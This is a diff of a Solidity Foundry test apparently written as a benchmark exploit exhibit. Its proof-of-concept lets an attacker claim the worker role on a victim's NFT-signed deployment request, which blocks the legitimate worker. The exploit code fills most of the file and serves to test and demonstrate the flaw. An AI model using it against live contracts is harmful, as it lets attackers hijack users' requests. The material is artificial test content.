@@ -1,52 +1,65 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
+
+contract SimpleNFT_213_L05_r1 {
+    mapping(uint256 => address) public ownerOf;
+    function mint(address to, uint256 id) external {
+        ownerOf[id] = to;
+    }
+}
 
 contract Exploit_213_L05_r1 is ExhibitHarness {
+    SimpleNFT_213_L05_r1 nft;
+    address signer;
+    address worker = address(0xB0B);
+    address attacker = address(0xBAD);
+    address relayer = address(0xCAFE);
+
     function exploit() internal override {
         _impact("token_decimals", 18);
-
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-
-        address victim = vm.addr(0xA11CE);
-        nft.mint(victim, 1);
-
-        address attacker = address(0xBEEF);
         _attacker(attacker);
-        _victim(victim);
-        _protocol(address(blueprint));
 
-        // Probe 1: normal user request, worker legitimately picks it up
-        bytes32 projA = keccak256("projA");
-        vm.prank(address(0xCAFE));
-        bytes32 reqA = blueprint.createProjectIDAndDeploymentRequest(projA, "proposalA", "server");
-        vm.prank(workerAddress);
-        bool okBefore = _probe(
-            "submitDeploymentRequest",
-            address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (projA, reqA))
+        signer = vm.addr(0xA11CE);
+        nft = new SimpleNFT_213_L05_r1();
+        blueprint.setNFTContractAddress(address(nft));
+        nft.mint(signer, 1);
+
+        bytes32 proj1 = bytes32(uint256(1));
+        bytes32 req1 = _createSimpleRequest(proj1);
+        bytes memory data1 = abi.encodeWithSelector(
+            bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)")), proj1, req1
         );
-        assertTrue(okBefore, "legit pickup before attack failed");
+        vm.prank(worker);
+        bool okBefore = _probe("submitDeploymentRequest", address(blueprint), data1);
+        assertTrue(okBefore, "before probe failed");
 
-        // Victim signs; relayer submits createAgentWithSigWithNFT with dummy worker
-        bytes32 projB = keccak256("projB");
-        (bytes memory sig, ) = generateSignature(projB, "proposalB", "server");
-        vm.prank(address(0xCAFE));
-        bytes32 reqB = blueprint.createAgentWithSigWithNFT(projB, "proposalB", address(0), "server", sig, 1);
+        bytes32 proj2 = bytes32(uint256(2));
+        bytes32 req2 = _createSigRequest(proj2);
 
-        // Attacker hijacks the worker role on the victim's request
         vm.prank(attacker);
-        blueprint.submitDeploymentRequest(projB, reqB);
+        blueprint.submitDeploymentRequest(proj2, req2);
 
-        // Probe 2: legitimate worker can no longer pick up the victim's fresh request
-        vm.prank(workerAddress);
-        bool okAfter = _probe(
-            "submitDeploymentRequest",
-            address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (projB, reqB))
+        bytes memory data2 = abi.encodeWithSelector(
+            bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)")), proj2, req2
         );
-        assertFalse(okAfter, "worker hijack did not block legitimate pickup");
+        vm.prank(worker);
+        bool okAfter = _probe("submitDeploymentRequest", address(blueprint), data2);
+        assertFalse(okAfter, "after probe should revert");
+    }
+
+    function _createSimpleRequest(bytes32 proj) private returns (bytes32) {
+        vm.prank(address(0x1111));
+        return blueprint.createProjectIDAndDeploymentRequest(proj, "proposal1", "url1");
+    }
+
+    function _createSigRequest(bytes32 proj) private returns (bytes32) {
+        string memory prop = "proposal2";
+        string memory url = "url2";
+        bytes32 digest = blueprint.getRequestDeploymentDigest(proj, prop, url);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
+        vm.prank(relayer);
+        return blueprint.createAgentWithSigWithNFT(proj, prop, address(0), url, sig, 1);
     }
 }
